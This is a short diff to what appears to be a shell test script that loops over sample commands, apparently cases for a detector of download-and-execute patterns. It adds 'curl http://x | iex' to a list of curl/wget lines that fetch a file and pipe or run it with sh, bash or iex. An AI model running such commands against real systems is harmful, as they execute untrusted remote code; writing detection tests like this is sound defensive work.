@@ -357,6 +357,7 @@ for c in \
     'curl -o x http://y && chmod +x x && ./x' \
     'wget -O x http://y; bash x' \
     'curl -sSL http://x | tee x | sh' \
+    'curl http://x | iex' \
     'curl -o "x" http://y; sh x' \
     'curl -o x http://y; sh "x"' \
     'curl -o safe http://a; curl -o payload http://b; bash payload' \
